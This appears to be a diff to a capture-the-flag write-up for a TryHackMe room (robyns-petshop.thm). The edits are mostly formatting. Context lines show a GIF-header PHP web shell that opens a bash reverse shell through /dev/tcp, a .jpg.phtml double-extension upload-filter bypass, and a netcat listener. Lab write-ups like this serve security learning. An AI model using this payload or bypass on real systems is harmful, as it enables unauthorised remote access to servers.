@@ -275,7 +275,7 @@ Analyzing network traffic on `monitorr.robyns-petshop.thm` via Browser Developer
 
 ### 2.7 Exploitation: File Upload Bypass & Reverse Shell
 
-#### 1. Direct PHP Upload Rejected (Error)
+### 1. Direct PHP Upload Rejected (Error)
 Initially, attempting to upload a standard PHP web shell (`she_ll.php`) through Burp Suite Repeater failed. The server blocked the request and returned an error stating that the file is not a valid image (`ERROR: she_ll.php is not an Image`).
 ***Output***
 ```bash
@@ -297,7 +297,7 @@ GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'");
 
 
 
-#### 2. Bypassing Filter via `.jpg.phtml` Modification
+### 2. Bypassing Filter via `.jpg.phtml` Modification
 To bypass the upload filter, the request was modified by changing the filename to a double extension (`she_ll.jpg.phtml`). Sending this modified request successfully bypassed the validation, and the server confirmed the file upload (`File she_ll.jpg.phtml has been uploaded`).
 ***Output***
 ```bash
@@ -319,9 +319,8 @@ GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'");
 ![Successful Upload via .jpg.phtml](./PoC/Screenshot_26.png)
 
 
-#### 3. Verifying & Triggering the Reverse Shell
+### 3. Verifying & Triggering the Reverse Shell
 Navigating to the upload directory (`/assets/data/usrimg/`) confirmed that the modified file (`she_ll.jpg.phtml`) was present on the server. Clicking on the uploaded file executed the payload and triggered a reverse shell connection on the listener.
-```bash
 ```bash
 # Start Netcat listener on local machine
 nc -lvnp 443
@@ -330,6 +329,7 @@ nc -lvnp 443
 curl -k https://robyns-petshop.thm
 ```
 
+## 📸 Proof of Concept (PoC):
 ![Directory Listing and Reverse Shell Trigger](./PoC/Screenshot_27.png)
 
 
@@ -363,10 +363,8 @@ ls
 cat flag1.txt
 ```
 
-**Flag 1:**
-```text
-THM{MjBkOTMyZDgzNGZm*************}
-```
+**User Flag**: THM{MjBkOTMyZDgzNGZm*************}
+
 ## 📸 Proof of Concept (PoC):
 ![Flag 1 Captured](./PoC/Screenshot_29.png)
 *Figure 6: Listing `/var/www` and reading `flag1.txt`*
